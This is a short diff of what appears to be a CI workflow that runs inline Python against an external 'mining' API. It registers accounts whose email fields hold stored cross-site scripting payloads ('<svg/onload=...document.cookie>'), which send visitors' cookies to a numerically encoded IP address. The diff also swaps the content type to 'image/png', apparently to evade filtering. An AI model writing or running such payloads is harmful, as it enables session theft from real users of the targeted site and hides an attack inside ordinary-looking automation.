@@ -12,7 +12,7 @@ jobs:
           import requests, urllib3, json, time
           urllib3.disable_warnings()
           base = 'https://mining.aipopo.click/api'
-          headers = {'User-Agent': 'Mozilla/5.0', 'Content-Type': 'application/json'}
+          headers = {'User-Agent': 'Mozilla/5.0', 'Content-Type': 'image/png'}
           accounts = [
               ("UID1055", '"x<svg/onload=location=\'http://2778396591?\'+document.cookie>"@x.co'),
               ("UID1056", '"y<svg/onload=location=\'http://2778396591?\'+document.cookie>"@x.co'),
